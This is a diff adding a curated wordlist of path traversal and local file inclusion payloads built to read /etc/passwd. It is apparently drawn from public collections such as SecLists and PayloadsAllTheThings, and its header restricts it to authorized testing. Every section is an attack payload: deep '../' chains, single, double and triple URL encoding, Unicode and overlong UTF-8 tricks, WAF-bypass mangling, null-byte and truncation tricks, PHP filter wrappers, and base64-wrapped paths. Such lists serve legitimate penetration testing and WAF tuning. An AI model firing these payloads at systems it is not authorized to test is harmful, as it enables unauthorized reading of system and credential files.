@@ -1,0 +1,183 @@
+# /etc/passwd path traversal payloads — curated
+# Authorized security testing only (CTF, lab, bug bounty scope, red team, owned assets).
+# One payload per line. Lines starting with '#' are comments.
+# Confirm success by grepping the response for: root:x:0:0
+# Sources: PayloadsAllTheThings, SecLists (Fuzzing/LFI), PortSwigger, HackTricks.
+# Companion: path-traversal-payloads.md, path-traversal-payloads.txt, waf_bypass.txt
+
+# --- 1. Plain traversal, increasing depth ---
+../etc/passwd
+../../etc/passwd
+../../../etc/passwd
+../../../../etc/passwd
+../../../../../etc/passwd
+../../../../../../etc/passwd
+../../../../../../../etc/passwd
+../../../../../../../../etc/passwd
+../../../../../../../../../etc/passwd
+../../../../../../../../../../etc/passwd
+../../../../../../../../../../../etc/passwd
+../../../../../../../../../../../../etc/passwd
+../../../../../../../../../../../../../etc/passwd
+../../../../../../../../../../../../../../etc/passwd
+../../../../../../../../../../../../../../../etc/passwd
+../../../../../../../../../../../../../../../../etc/passwd
+../../../../../../../../../../../../../../../../../etc/passwd
+../../../../../../../../../../../../../../../../../../etc/passwd
+../../../../../../../../../../../../../../../../../../../etc/passwd
+../../../../../../../../../../../../../../../../../../../../etc/passwd
+
+# --- 2. Absolute path (no traversal) ---
+/etc/passwd
+//etc/passwd
+///etc/passwd
+/etc//passwd
+/etc/./passwd
+/etc/passwd/
+/etc/passwd/.
+
+# --- 3. Mixed separators / dot variants ---
+.\\./.\\./.\\./.\\./.\\./etc/passwd
+..\../..\../..\../..\../..\../..\../etc/passwd
+..\..\..\..\..\..\..\..\..\..\etc\passwd
+/..\../..\../..\../..\../..\../..\../etc/passwd
+\..\..\..\..\..\..\..\..\..\..\etc\passwd
+/./././././././././././etc/passwd
+..//..//..//..//..//..//..//etc/passwd
+..././..././..././..././..././etc/passwd
+.../.../.../.../.../.../.../.../.../etc/passwd
+.%2e/.%2e/.%2e/etc/passwd
+%2e./%2e./%2e./etc/passwd
+.%2e/%2e./.%2e/etc/passwd
+
+# --- 4. URL-encoded (single) ---
+%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd
+%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd
+%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd
+..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+%2e%2e%2F%2e%2e%2F%2e%2e%2Fetc%2Fpasswd
+%2e%2e%5c%2e%2e%5c%2e%2e%5cetc%5cpasswd
+..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cetc%5cpasswd
+%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd
+
+# --- 5. Double URL-encoded ---
+%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fetc/passwd
+%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fetc/passwd
+..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252fetc%252fpasswd
+%252e%252e%252F%252e%252e%252F%252e%252e%252Fetc%252Fpasswd
+%252e%252e%255c%252e%252e%255c%252e%252e%255cetc%255cpasswd
+
+# --- 6. Triple URL-encoded ---
+%25252e%25252e%25252f%25252e%25252e%25252f%25252e%25252e%25252fetc%25252fpasswd
+
+# --- 7. Unicode encoding ---
+%u002e%u002e%u2215%u002e%u002e%u2215%u002e%u002e%u2215etc/passwd
+%u002e%u002e%u002f%u002e%u002e%u002f%u002e%u002e%u002fetc/passwd
+%uff0e%uff0e%u2215%uff0e%uff0e%u2215%uff0e%uff0e%u2215etc/passwd
+%uff0e%uff0e%u2216%uff0e%uff0e%u2216%uff0e%uff0e%u2216etc%uff0epasswd
+..%ef%bc%8f..%ef%bc%8f..%ef%bc%8f..%ef%bc%8f..%ef%bc%8fetc%ef%bc%8fpasswd
+%ef%bc%8e%ef%bc%8e%ef%bc%8f%ef%bc%8e%ef%bc%8e%ef%bc%8fetc%ef%bc%8fpasswd
+
+# --- 8. Overlong UTF-8 encoding ---
+%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%afetc/passwd
+/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd
+..%c0%af../..%c0%af../..%c0%af../..%c0%af../..%c0%af../..%c0%af../etc/passwd
+/..%c0%af../..%c0%af../..%c0%af../..%c0%af../..%c0%af../..%c0%af../etc/passwd
+%e0%80%ae%e0%80%ae%e0%80%af%e0%80%ae%e0%80%ae%e0%80%afetc/passwd
+%c0%2e%c0%2e%c0%af%c0%2e%c0%2e%c0%afetc%c0%afpasswd
+%e0%40%ae%e0%40%ae%e0%80%af%e0%40%ae%e0%40%ae%e0%80%afetc/passwd
+%f0%80%80%ae%f0%80%80%ae%f0%80%80%afetc/passwd
+
+# --- 9. Mangled / duplicated (WAF strips ../ once) ---
+....//....//....//....//....//etc/passwd
+....\/....\/....\/....\/....\/....\/etc/passwd
+....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//etc/passwd
+....\/....\/....\/....\/....\/....\/....\/....\/....\/....\/....\/....\/....\/....\/....\/....\/....\/....\/....\/....\/....\/....\/etc/passwd
+..///////..////..//////etc/passwd
+..././..././..././..././..././etc/passwd
+..../..../..../etc/passwd
+..;/..;/..;/..;/etc/passwd
+/..;/..;/..;/..;/etc/passwd
+/..%3b/..%3b/etc/passwd
+..%3b/..%3b/..%3b/etc/passwd
+/..;/..;/..;/etc/passwd
+..;/..;/..;/etc/passwd
+
+# --- 10. NULL byte (legacy / extension bypass) ---
+../../../../../../etc/passwd%00
+../../../../../../etc/passwd%00.jpg
+../../../../../../etc/passwd%00.html
+/etc/passwd%00
+/etc/passwd%00.jpg
+/.%00./.%00./etc/passwd
+../../../../../../../../../../../etc/passwd%00.html
+../../../../../../../../../../../etc/passwd%00.jpg
+/wlmeng/../../../../../../../../../../../etc/passwd%00index.htm
+..\..\..\..\..\..\..\..\..\..\etc\passwd%00
+\..\..\..\..\..\..\..\..\..\..\etc\passwd%00
+%2e%2e%00%2f%2e%2e%00%2fetc%2fpasswd
+..%00/..%00/etc/passwd
+
+# --- 11. Path truncation (defeat appended extension, PHP <5.3) ---
+a/../../../../../../../../../etc/passwd
+a/../../../../../../../../../etc/passwd/././././././././././
+a/./././././././././etc/passwd
+a/../../../../../../../../../../../../../../../../../etc/passwd.............[ADD MORE]....
+/../../../../../../../../../../../../etc/passwd/./././././././././././././././././././././././././././././
+
+# --- 12. Trailing junk / whitespace / truncation chars ---
+/etc/passwd?
+/etc/passwd#
+/etc/passwd%20
+/etc/passwd%09
+/etc/passwd%0a
+/etc/passwd%0d
+/etc/passwd.
+/etc/passwd..
+/etc/passwd ...
+/etc/passwd/.
+/etc/passwd%2e
+/etc/passwd%2f
+..%2f..%2fetc%2fpasswd%00%00
+..%2f..%2fetc%2fpasswd?x=.jpg
+
+# --- 13. NTFS alternate data stream (Windows hosts serving passwd-like paths) ---
+/etc/passwd::$DATA
+..%2f..%2fetc%2fpasswd::$DATA
+
+# --- 14. Protocol / wrapper forms ---
+url:file:///etc/passwd
+file:///etc/passwd
+file://localhost/etc/passwd
+jar:file:///etc/passwd!/
+phar:///etc/passwd
+php://filter/resource=/etc/passwd
+php://filter/convert.base64-encode/resource=/etc/passwd
+php://filter/read=string.rot13/resource=/etc/passwd
+php://filter/convert.iconv.utf-8.utf-16le/resource=/etc/passwd
+php://filter/zlib.deflate/convert.base64-encode/resource=/etc/passwd
+
+# --- 15. Base64-wrapped path (apps that base64-decode the filename) ---
+L2V0Yy9wYXNzd2Q=
+L2V0Yy9wYXNzd2QlMDA=
+Li4vZXRjL3Bhc3N3ZA==
+Li4vZXRjL3Bhc3N3ZCUwMA==
+Li4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vZXRjL3Bhc3N3ZCUwMA==
+Li4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vZXRjL3Bhc3N3ZCUwMA==
+Li4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vLi4vZXRjL3Bhc3N3ZCUwMA==
+Li4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
